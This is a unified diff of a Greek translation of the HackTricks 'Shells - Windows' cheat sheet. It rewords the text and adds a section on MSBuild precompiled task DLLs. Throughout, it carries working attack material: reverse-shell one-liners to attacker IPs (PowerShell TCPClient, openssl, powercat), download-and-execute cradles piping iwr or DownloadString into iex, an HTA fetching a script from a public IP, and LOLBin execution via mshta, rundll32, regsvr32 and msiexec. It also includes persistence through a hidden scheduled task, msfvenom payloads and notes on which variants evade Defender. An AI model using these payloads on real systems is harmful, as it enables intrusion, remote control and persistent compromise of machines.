@@ -1,13 +1,13 @@
-# <span class="translation-source-anchor" id="shells---windows"></span>Κέλυφη - Windows
+# <span class="translation-source-anchor" id="shells---windows"></span>Κελύφη — Windows
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## Lolbas
 
 Η σελίδα [lolbas-project.github.io](https://lolbas-project.github.io/) αφορά τα Windows, όπως ακριβώς η [https://gtfobins.github.io/](https://gtfobins.github.io/) αφορά το Linux.<sup>[[13]](#references)[[14]](#references)</sup>
-Τα Windows χρησιμοποιούν διακριτικά πρόσβασης και προνόμια για την ασφάλεια διεργασιών, ενώ τα Windows 11 περιλαμβάνουν επίσης μια προαιρετική εντολή `sudo`.<sup>[[11]](#references)[[12]](#references)</sup> Είναι χρήσιμο να γνωρίζετε **πώς** μπορούν να χρησιμοποιηθούν (κακόβουλα) ορισμένα **δυαδικά αρχεία** για την εκτέλεση απροσδόκητων ενεργειών, όπως η **εκτέλεση αυθαίρετου κώδικα**.<sup>[[13]](#references)</sup>
+Τα Windows χρησιμοποιούν διακριτικά πρόσβασης και δικαιώματα για την ασφάλεια των διεργασιών, και τα Windows 11 περιλαμβάνουν επίσης την προαιρετική εντολή `sudo`.<sup>[[11]](#references)[[12]](#references)</sup> Είναι χρήσιμο να γνωρίζουμε **πώς** ορισμένα **δυαδικά αρχεία** μπορούν να χρησιμοποιηθούν για την εκτέλεση μη αναμενόμενων ενεργειών, όπως η **εκτέλεση αυθαίρετου κώδικα**.<sup>[[13]](#references)</sup>
 
-Τα βασικά payloads αντίστροφου κελύφους για Windows που συγκεντρώνονται παρακάτω τεκμηριώνονται επίσης στα cheat sheets των HighOn.Coffee και PayloadsAllTheThings· προσαρμόστε τις διαδρομές και τους εγκατεστημένους διερμηνευτές για τον στόχο.<sup>[[1]](#references)[[4]](#references)</sup>
+Τα βασικά payloads αντίστροφου κελύφους για Windows που συγκεντρώνονται παρακάτω τεκμηριώνονται επίσης στα cheat sheets των HighOn.Coffee και PayloadsAllTheThings· προσαρμόστε τις διαδρομές και τους εγκατεστημένους διερμηνευτές για το σύστημα-στόχο.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## NC
 
@@ -35,7 +35,7 @@ ncat -l <PORT eg.443> --ssl
 
 ## SBD
 
-**Το [sbd](https://www.kali.org/tools/sbd/) είναι μια φορητή και ασφαλής εναλλακτική του Netcat**. Λειτουργεί σε συστήματα τύπου Unix και Win32. Με δυνατότητες όπως ισχυρή κρυπτογράφηση, εκτέλεση προγραμμάτων, προσαρμόσιμες θύρες προέλευσης και συνεχή επανασύνδεση, το sbd προσφέρει μια ευέλικτη λύση για επικοινωνία TCP/IP. Οι χρήστες Windows μπορούν να χρησιμοποιήσουν την έκδοση sbd.exe από τη διανομή Kali Linux ως αξιόπιστη αντικατάσταση του Netcat.<sup>[[15]](#references)</sup>
+**[sbd](https://www.kali.org/tools/sbd/) είναι μια φορητή και ασφαλής εναλλακτική του Netcat**. Λειτουργεί σε συστήματα τύπου Unix και Win32. Με δυνατότητες όπως ισχυρή κρυπτογράφηση, εκτέλεση προγραμμάτων, προσαρμόσιμες θύρες προέλευσης και συνεχή επανασύνδεση, το sbd προσφέρει μια ευέλικτη λύση για επικοινωνία TCP/IP. Για χρήστες Windows, η έκδοση sbd.exe από τη διανομή Kali Linux μπορεί να χρησιμοποιηθεί ως αξιόπιστη αντικατάσταση του Netcat.<sup>[[15]](#references)</sup>
 
 ```bash
 # Victims machine
@@ -96,7 +96,7 @@ openssl s_client -quiet -connect <ATTACKER_IP>:<PORT1>|/bin/bash|openssl s_clien
 openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_client -quiet -connect <ATTACKER_IP>:<PORT2>
 ```
 
-## Powershell
+## PowerShell
 
 ```bash
 powershell -exec bypass -c "(New-Object Net.WebClient).Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;iwr('http://10.2.0.5/shell.ps1')|iex"
@@ -105,23 +105,23 @@ Start-Process -NoNewWindow powershell "IEX(New-Object Net.WebClient).downloadStr
 echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.13:8000/PowerUp.ps1') | powershell -noprofile
 ```
 
-Διεργασία που πραγματοποιεί δικτυακή κλήση: **powershell.exe**\
-Payload εγγράφηκε στον δίσκο: **ΟΧΙ** (_τουλάχιστον πουθενά δεν μπόρεσα να εντοπίσω χρησιμοποιώντας το procmon !_).<sup>[[5]](#references)</sup>
+Διεργασία που πραγματοποιεί την κλήση δικτύου: **powershell.exe**\
+Payload εγγεγραμμένο στον δίσκο: **ΟΧΙ** (_τουλάχιστον, πουθενά όπου μπόρεσα να εντοπίσω με το procmon !_).<sup>[[5]](#references)</sup>
 
 ```bash
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
-Διεργασία που πραγματοποιεί κλήση δικτύου: **svchost.exe**\
-Φορτίο που εγγράφεται στον δίσκο: **τοπική cache του client WebDAV**.<sup>[[5]](#references)</sup>
+Διεργασία που πραγματοποιεί την κλήση δικτύου: **svchost.exe**\
+Payload εγγεγραμμένο στον δίσκο: **τοπική προσωρινή μνήμη του προγράμματος-πελάτη WebDAV**.<sup>[[5]](#references)</sup>
 
-**Μονογραμμική εντολή:**
+**Σύντομη περιγραφή:**
 
 ```bash
 $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
-**Βρείτε περισσότερες πληροφορίες για διαφορετικά κελύφη Powershell στο τέλος αυτού του εγγράφου**
+**Δείτε περισσότερες πληροφορίες για τα διάφορα κελύφη PowerShell στο τέλος αυτού του εγγράφου**
 
 ## Mshta
 
@@ -139,13 +139,13 @@ mshta http://webserver/payload.hta
 mshta \\webdavserver\folder\payload.hta
 ```
 
-#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**Παράδειγμα αντίστροφου κελύφους hta-psh (χρήση hta για λήψη και εκτέλεση οπίσθιας πόρτας PS)**
+#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**Παράδειγμα αντίστροφου κελύφους hta-psh (χρησιμοποιήστε hta για λήψη και εκτέλεση μιας κερκόπορτας PS)**
 
 ```xml
  <scRipt language="VBscRipT">CreateObject("WscrIpt.SheLL").Run "powershell -ep bypass -w hidden IEX (New-ObjEct System.Net.Webclient).DownloadString('http://119.91.129.12:8080/1.ps1')"</scRipt>
 ```
 
-**Μπορείτε πολύ εύκολα να κατεβάσετε και να εκτελέσετε ένα Koadic zombie χρησιμοποιώντας τον stager hta**.<sup>[[3]](#references)</sup>
+**Μπορείτε να κατεβάσετε και να εκτελέσετε πολύ εύκολα ένα Koadic zombie χρησιμοποιώντας το stager hta**.<sup>[[3]](#references)</sup>
 
 #### <span class="translation-source-anchor" id="hta-example"></span>Παράδειγμα hta
 
@@ -203,7 +203,7 @@ Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given
 
 ## **Rundll32**
 
-[**Παράδειγμα DLL hello world**](https://github.com/carterjones/hello-world-dll)
+[**Παράδειγμα DLL «hello world»**](https://github.com/carterjones/hello-world-dll)
 
 - [Από εδώ](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
@@ -215,11 +215,11 @@ rundll32 \\webdavserver\folder\payload.dll,entrypoint
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication";o=GetObject("script:http://webserver/payload.sct");window.close();
 ```
 
-**Εντοπίζεται από το Defender**
+**Εντοπίστηκε από το Defender**
 
 **Rundll32 - sct**
 
-Χρησιμοποιήστε ξανά το scriptlet που εμφανίζεται στην ενότητα [mshta - sct](#mshta-sct)· το αρχικό σχόλιό του περιέχει τον αντίστοιχο launcher `rundll32.exe`.<sup>[[8]](#references)</sup>
+Χρησιμοποιήστε ξανά το scriptlet που εμφανίζεται στην ενότητα [mshta - sct](#mshta-sct)· το αρχικό σχόλιό του περιέχει τον αντίστοιχο εκκινητή `rundll32.exe`.<sup>[[8]](#references)</sup>
 
 #### **Rundll32 - Metasploit**
 
@@ -252,14 +252,14 @@ regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
 regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 ```
 
-**Εντοπίστηκε από τον αμυνόμενο**
+**Εντοπίστηκε από το Defender**
 
-#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – αυθαίρετη εξαγωγή DLL με όρισμα /i (έλεγχος εκτέλεσης & persistence)
+#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – αυθαίρετη εξαγωγή DLL με όρισμα /i (έλεγχος πρόσβασης και διατήρηση πρόσβασης)
 
-Εκτός από τη φόρτωση απομακρυσμένων scriptlet (`scrobj.dll`), το `regsvr32.exe` φορτώνει ένα τοπικό DLL και καλεί τις εξαγωγές `DllRegisterServer`/`DllUnregisterServer`. Οι προσαρμοσμένοι φορτωτές συχνά κάνουν κατάχρηση αυτού του μηχανισμού για να εκτελέσουν αυθαίρετο κώδικα, ενώ παράλληλα περνούν απαρατήρητοι ως υπογεγραμμένο LOLBin. Δύο τακτικές που έχουν παρατηρηθεί στην πράξη:<sup>[[6]](#references)</sup>
+Εκτός από τη φόρτωση απομακρυσμένων scriptlet (`scrobj.dll`), το `regsvr32.exe` φορτώνει μια τοπική DLL και καλεί τις εξαγωγές της `DllRegisterServer`/`DllUnregisterServer`. Οι προσαρμοσμένοι φορτωτές καταχρώνται συχνά αυτή τη δυνατότητα για να εκτελέσουν αυθαίρετο κώδικα, ενώ παράλληλα μεταμφιέζονται ως υπογεγραμμένο LOLBin. Δύο τεχνικές που έχουν παρατηρηθεί στην πράξη:<sup>[[6]](#references)</sup>
 
-- Όρισμα ελέγχου εκτέλεσης: το DLL τερματίζεται αν δεν δοθεί ένας συγκεκριμένος διακόπτης μέσω του `/i:<arg>`, π.χ. `/i:--type=renderer` ώστε να μιμείται διεργασίες-θυγατρικές renderer του Chromium. Αυτό περιορίζει την τυχαία εκτέλεση και δυσκολεύει τα sandbox.
-- Persistence: προγραμματίστε την εκτέλεση του DLL από το `regsvr32` με αθόρυβη λειτουργία, υψηλά προνόμια και το απαιτούμενο όρισμα `/i`, μεταμφιέζοντάς την σε εργασία ενημέρωσης:
+- Επιχείρημα ελέγχου πρόσβασης: η DLL τερματίζεται, εκτός αν της δοθεί ένας συγκεκριμένος διακόπτης μέσω του `/i:<arg>`, π.χ. `/i:--type=renderer`, ώστε να μιμείται θυγατρικές διεργασίες απόδοσης του Chromium. Αυτό μειώνει τις τυχαίες εκτελέσεις και δυσκολεύει τα sandbox.
+- Μονιμότητα: προγραμματίστε την εκτέλεση του `regsvr32` για να εκτελεί τη DLL αθόρυβα, με υψηλά δικαιώματα και το απαιτούμενο όρισμα `/i`, μεταμφιεσμένο ως εργασία ενημέρωσης:
   ```powershell
   Register-ScheduledTask \
     -Action (New-ScheduledTaskAction -Execute "regsvr32" -Argument "/s /i:--type=renderer \"%APPDATA%\Microsoft\SystemCertificates\<name>.dll\"") \
@@ -270,7 +270,7 @@ regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
     -RunLevel Highest
   ```
 
-Δείτε επίσης: παραλλαγή του ClickFix που μεταφέρει περιεχόμενο από το πρόχειρο στο PowerShell, το οποίο προετοιμάζει ένα JS loader και αργότερα εξασφαλίζει επιμονή με το `regsvr32`.<sup>[[6]](#references)</sup>
+Δείτε επίσης: την παραλλαγή ClickFix που μεταφέρει περιεχόμενο από το πρόχειρο στο PowerShell, προετοιμάζει έναν φορτωτή JS και αργότερα εξασφαλίζει μονιμότητα με το `regsvr32`.<sup>[[6]](#references)</sup>
 {{#ref}}
 ../../generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.md
 {{#endref}}
@@ -306,7 +306,7 @@ run
 #You will be given the command to run in the victim: regsvr32 /s /n /u /i:http://10.2.0.5:8080/82j8mC8JBblt.sct scrobj.dll
 ```
 
-**Μπορείτε να κατεβάσετε και να εκτελέσετε πολύ εύκολα ένα Koadic zombie χρησιμοποιώντας το stager regsvr**.<sup>[[3]](#references)</sup>
+**Μπορείτε εύκολα να κατεβάσετε και να εκτελέσετε ένα Koadic zombie χρησιμοποιώντας το stager regsvr**.<sup>[[3]](#references)</sup>
 
 ## Certutil
 
@@ -346,8 +346,8 @@ msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > sh
 \\webdavserver\folder\batchfile.bat
 ```
 
-Διεργασία που πραγματοποιεί την κλήση δικτύου: **svchost.exe**\
-Payload που εγγράφεται στον δίσκο: **Τοπική προσωρινή μνήμη του client WebDAV**.<sup>[[5]](#references)</sup>
+Διεργασία που πραγματοποιεί κλήση δικτύου: **svchost.exe**\
+Φορτίο γραμμένο στον δίσκο: **τοπική cache του προγράμματος-πελάτη WebDAV**.<sup>[[5]](#references)</sup>
 
 ```bash
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 > shell.bat
@@ -369,7 +369,7 @@ msfvenom -p windows/meterpreter/reverse_tcp lhost=10.2.0.5 lport=1234 -f msi > s
 python -m SimpleHTTPServer 80
 ```
 
-Θύμα:
+Victim:
 
 ```
 victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
@@ -401,7 +401,7 @@ wmic os get /format:"https://webserver/payload.xsl"
 
 **Δεν εντοπίστηκε**
 
-**Μπορείτε να κατεβάσετε και να εκτελέσετε πολύ εύκολα ένα Koadic zombie χρησιμοποιώντας τον stager wmic**.<sup>[[3]](#references)</sup>
+**Μπορείτε πολύ εύκολα να κατεβάσετε και να εκτελέσετε ένα Koadic zombie χρησιμοποιώντας το stager wmic**.<sup>[[3]](#references)</sup>
 
 ## Msbuild
 
@@ -411,7 +411,7 @@ wmic os get /format:"https://webserver/payload.xsl"
 cmd /V /c "set MB="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe" & !MB! /noautoresponse /preprocess \\webdavserver\folder\payload.xml > payload.xml & !MB! payload.xml"
 ```
 
-Αυτό το έργο τεκμηριώνει το MSBuildShell ως κεντρικό υπολογιστή PowerShell που μπορεί να παρακάμψει τη λευκή λίστα εφαρμογών και τους περιορισμούς του `powershell.exe` και να παρέχει ένα κέλυφος παρόμοιο με το PowerShell.<sup>[[16]](#references)</sup>\
+Το έργο τεκμηριώνει το MSBuildShell ως κεντρικό υπολογιστή PowerShell που μπορεί να παρακάμψει τη λίστα επιτρεπόμενων εφαρμογών και τους περιορισμούς του `powershell.exe`, παρέχοντας ένα κέλυφος τύπου PowerShell.<sup>[[16]](#references)</sup>\
 Απλώς κατεβάστε το και εκτελέστε το: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
 
 ```
@@ -420,17 +420,43 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 **Δεν εντοπίστηκε**
 
-Ένα κακόβουλο έργο C# μπορεί επίσης να εκτελέσει έναν [στόχο MSBuild κατά τον σχεδιασμό όταν ανοίγεται στο Visual Studio](../../desktop-application-security/visual-studio-project-msbuild-execution.md), πριν κάποιος επικαλεστεί ρητά το `MSBuild.exe` ή κάνει build του έργου.<sup>[[28]](#references)</sup>
+Ένα κακόβουλο έργο C# μπορεί επίσης να εκτελέσει έναν [στόχο σχεδίασης MSBuild κατά το άνοιγμα στο Visual Studio](../../desktop-application-security/visual-studio-project-msbuild-execution.md), πριν κάποιος καλέσει ρητά το `MSBuild.exe` ή δημιουργήσει το έργο.<sup>[[28]](#references)</sup>
+
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>Προμεταγλωττισμένες εργασίες .NET
+
+Αντί να ενσωματώσετε ενσωματωμένο κώδικα C# στο έργο, δηλώστε μια **προμεταγλωττισμένη DLL εργασίας** με το `UsingTask`.<sup>[[29]](#references)</sup> Η κλάση που αναφέρεται πρέπει να υλοποιεί το `Microsoft.Build.Framework.ITask`, συνήθως κληρονομώντας από το `Microsoft.Build.Utilities.Task` και παρακάμπτοντας τη μέθοδο `Execute()`. Μια αυθαίρετη DLL .NET δεν αρκεί.<sup>[[30]](#references)</sup>
+
+Η Netskope τεκμηρίωσε το ακόλουθο αρχείο έργου (`NovosUpdater.csproj`), μαζί με ένα μετονομασμένο εκτελέσιμο MSBuild του .NET Framework υπογεγραμμένο από τη Microsoft (`NovosUpdater.exe`) και τη DLL εργασίας του, σε έναν κατάλογο εγγράψιμο από τον χρήστη. Ο στόχος καλεί την εργασία που βασίζεται στη DLL χωρίς ενσωματωμένο σώμα `CodeTaskFactory`.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+Η τεκμηριωμένη κλήση χρησιμοποιεί το μετονομασμένο εκτελέσιμο MSBuild:<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**Φόρτωση συναρμολόγησης:** μια σχετική τιμή `AssemblyFile` επιλύεται σε σχέση με τον κατάλογο του αρχείου έργου ή του αρχείου targets που δηλώνει το `UsingTask`, **όχι τον τρέχοντα κατάλογο του κελύφους**. Η δήλωση από μόνη της δεν φορτώνει τη συναρμολόγηση. Το MSBuild τη φορτώνει όταν χρησιμοποιηθεί για πρώτη φορά η εργασία.<sup>[[29]](#references)</sup>
+
+**Χρόνος εκτέλεσης και αρχιτεκτονική:** Το `Runtime="CLR4"` απαιτεί MSBuild του .NET Framework. Η έκδοση .NET του MSBuild που χρησιμοποιείται από το `dotnet build` δεν μπορεί να εκτελέσει εργασίες `CLR4`. Αν η εκτελούμενη μηχανή δεν πληροί τις απαιτήσεις χρόνου εκτέλεσης ή αρχιτεκτονικής, το MSBuild μπορεί να χρησιμοποιήσει ξεχωριστή διεργασία φιλοξενίας εργασιών αντί να εκτελέσει την εργασία εντός της διεργασίας.<sup>[[29]](#references)</sup>
 
 ## **CSC**
 
-Μεταγλώττιση κώδικα C# στον υπολογιστή του θύματος.<sup>[[17]](#references)[[18]](#references)</sup>
+Μεταγλωττίστε κώδικα C# στον υπολογιστή του θύματος.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /unsafe /out:shell.exe shell.cs
 ```
 
-Μπορείτε να κατεβάσετε ένα βασικό reverse shell σε C# από εδώ: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
+Μπορείτε να κατεβάσετε ένα βασικό αντίστροφο κέλυφος C# από εδώ: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
 
 **Δεν εντοπίστηκε**
 
@@ -458,43 +484,43 @@ odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 
 [**https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2**](https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2).<sup>[[2]](#references)</sup>
 
-## <span class="translation-source-anchor" id="powershell-shells"></span>Κέλυφη Powershell
+## <span class="translation-source-anchor" id="powershell-shells"></span>Κονσόλες PowerShell
 
 ### PS-Nishang
 
 [https://github.com/samratashok/nishang](https://github.com/samratashok/nishang)
 
-Στον φάκελο **Shells** υπάρχουν πολλά διαφορετικά κελύφη. Για να κατεβάσετε και να εκτελέσετε το Invoke-_PowerShellTcp.ps1_, δημιουργήστε ένα αντίγραφο του script και προσθέστε στο τέλος του αρχείου:<sup>[[19]](#references)</sup>
+Στον φάκελο **Shells** υπάρχουν πολλά διαφορετικά κελύφη. Για να κατεβάσετε και να εκτελέσετε το Invoke-_PowerShellTcp.ps1_ , δημιουργήστε ένα αντίγραφο του σεναρίου και προσθέστε στο τέλος του αρχείου:<sup>[[19]](#references)</sup>
 
 ```
 Invoke-PowerShellTcp -Reverse -IPAddress 10.2.0.5 -Port 4444
 ```
 
-Ξεκινήστε να διαθέτετε το script μέσω ενός web server και εκτελέστε το στην πλευρά του θύματος:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
+Ξεκινήστε να φιλοξενείτε το σενάριο σε έναν διακομιστή ιστού και εκτελέστε το στην πλευρά του θύματος:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
 ```
 
-Το Defender δεν το ανιχνεύει ως κακόβουλο κώδικα (ακόμα, 3/04/2019).
+Το Defender δεν το εντοπίζει ως κακόβουλο κώδικα (ακόμη, 3/04/2019).
 
-**TODO: Έλεγχος άλλων shells του nishang**
+**TODO: Ελέγξτε και άλλα κελύφη nishang**
 
 ### **PS-Powercat**
 
 [**https://github.com/besimorhino/powercat**](https://github.com/besimorhino/powercat)
 
-Κατεβάστε το, εκκινήστε έναν web server, εκκινήστε τον listener και εκτελέστε το στην πλευρά του θύματος:<sup>[[22]](#references)</sup>
+Κατεβάστε το, ξεκινήστε έναν διακομιστή ιστού, ξεκινήστε τον ακροατή και εκτελέστε το στην πλευρά του θύματος:<sup>[[22]](#references)</sup>
 
 ```
  powershell -exec bypass -c "iwr('http://10.2.0.5/powercat.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-Το Defender δεν το ανιχνεύει ως κακόβουλο κώδικα (ακόμα, 3/04/2019).
+Το Defender δεν το εντοπίζει ως κακόβουλο κώδικα (ακόμη, 3/04/2019).
 
-**Άλλες επιλογές που προσφέρει το powercat:**
+**Άλλες δυνατότητες που προσφέρει το powercat:**
 
-Bind shells, Reverse shell (TCP, UDP, DNS), ανακατεύθυνση θύρας, μεταφόρτωση/λήψη, δημιουργία payloads, φιλοξενία αρχείων...<sup>[[22]](#references)</sup>
+Δεσμευμένα κελύφη, αντίστροφο κέλυφος (TCP, UDP, DNS), ανακατεύθυνση θυρών, μεταφόρτωση/λήψη, δημιουργία payload, φιλοξενία αρχείων...<sup>[[22]](#references)</sup>
 
 ```
 Serve a cmd Shell:
@@ -517,19 +543,19 @@ Start A Persistent Server That Serves a File:
 
 [https://github.com/EmpireProject/Empire](https://github.com/EmpireProject/Empire)
 
-Δημιουργήστε έναν εκκινητή PowerShell, αποθηκεύστε τον σε αρχείο και κατεβάστε τον και εκτελέστε τον.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
+Δημιουργήστε έναν εκκινητή PowerShell, αποθηκεύστε τον σε ένα αρχείο και κατεβάστε τον και εκτελέστε τον.<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-**Εντοπίστηκε ως κακόβουλος κώδικας**
+**Εντοπίζεται ως κακόβουλος κώδικας**
 
 ### MSF-Unicorn
 
 [https://github.com/trustedsec/unicorn](https://github.com/trustedsec/unicorn)
 
-Δημιουργήστε μια έκδοση PowerShell του backdoor του Metasploit χρησιμοποιώντας το unicorn.<sup>[[24]](#references)</sup>
+Δημιουργήστε μια έκδοση PowerShell του backdoor του Metasploit χρησιμοποιώντας το Unicorn.<sup>[[24]](#references)</sup>
 
 ```
 python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
@@ -541,7 +567,7 @@ python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
 msfconsole -r unicorn.rc
 ```
 
-Εκκινήστε έναν web server που φιλοξενεί το αρχείο _powershell_attack.txt_ και εκτελέστε στο θύμα:<sup>[[24]](#references)</sup>
+Εκκινήστε έναν διακομιστή ιστού που παρέχει το αρχείο _powershell_attack.txt_ και εκτελέστε στον υπολογιστή-θύμα:<sup>[[24]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
@@ -551,29 +577,29 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 
 ## <span class="translation-source-anchor" id="more"></span>Περισσότερα
 
-[PS>Attack](https://github.com/jaredhaight/PSAttack) Κονσόλα PS με προφορτωμένες ορισμένες επιθετικές μονάδες PS (κρυπτογραφημένες)\
+[PS>Attack](https://github.com/jaredhaight/PSAttack) Κονσόλα PS με προφορτωμένες (κρυπτογραφημένες) επιθετικές μονάδες PS\
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
-[WinPWN](https://github.com/SecureThisShit/WinPwn) Κονσόλα PS με ορισμένες επιθετικές μονάδες PS και ανίχνευση proxy (IEX).<sup>[[25]](#references)</sup>
+WinPWN](https://github.com/SecureThisShit/WinPwn) Κονσόλα PS με ορισμένες επιθετικές μονάδες PS και ανίχνευση διακομιστή μεσολάβησης (IEX).<sup>[[25]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
-- [1] [Συνοπτικός οδηγός Reverse Shell: PHP, ASP, Netcat, Bash και Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Τα GitHub Gists του Arno0x](https://gist.github.com/Arno0x)
-- [3] [Koadic – Πλαίσιο Command & Control COM](https://www.hackingarticles.in/koadic-com-command-control-framework/)
-- [4] [Συνοπτικός οδηγός Reverse Shell - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [Μονογραμμικές εντολές Windows για λήψη απομακρυσμένου payload και εκτέλεση αυθαίρετου κώδικα](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [6] [Έρευνα Check Point – Κάτω από την αγνή κουρτίνα: Από RAT σε Builder και σε Coder](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [1] [Οδηγός αντίστροφου κελύφους: PHP, ASP, Netcat, Bash και Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [GitHub Gists του Arno0x](https://gist.github.com/Arno0x)
+- [3] [Koadic – Πλαίσιο εντολών και ελέγχου COM](https://www.hackingarticles.in/koadic-com-command-control-framework/)
+- [4] [Σκονάκι για αντίστροφο κέλυφος - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [Μονογραμμικές εντολές Windows για λήψη απομακρυσμένου φορτίου και εκτέλεση αυθαίρετου κώδικα](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
+- [6] [Check Point Research – Πίσω από την καθαρή κουρτίνα: Από RAT σε δημιουργό και προγραμματιστή](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
 - [7] [calc.hta – Παράδειγμα αντίστροφης εκτέλεσης HTA (gist του Arno0x)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
 - [8] [scriptlet.sct – Παράδειγμα scriptlet mshta/rundll32 (gist του Arno0x)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
 - [9] [regsvr32.sct – Παράδειγμα scriptlet Regsvr32 (gist του Arno0x)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
-- [10] [wmic.xsl – Παράδειγμα φύλλου στυλ XSL WMIC (gist του Arno0x)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
+- [10] [wmic.xsl – Παράδειγμα φύλλου στυλ XSL του WMIC (gist του Arno0x)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
 - [11] [Διακριτικά πρόσβασης – Εφαρμογές Win32 (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
 - [12] [Sudo για Windows (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/advanced-settings/sudo/)
 - [13] [LOLBAS](https://lolbas-project.github.io/)
 - [14] [GTFOBins](https://gtfobins.github.io/)
 - [15] [sbd | Εργαλεία Kali Linux](https://www.kali.org/tools/sbd/)
 - [16] [MSBuildShell](https://github.com/Cn33liz/MSBuildShell)
-- [17] [Επιλογές μεταγλωττιστή – κανόνες δυνατοτήτων γλώσσας (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
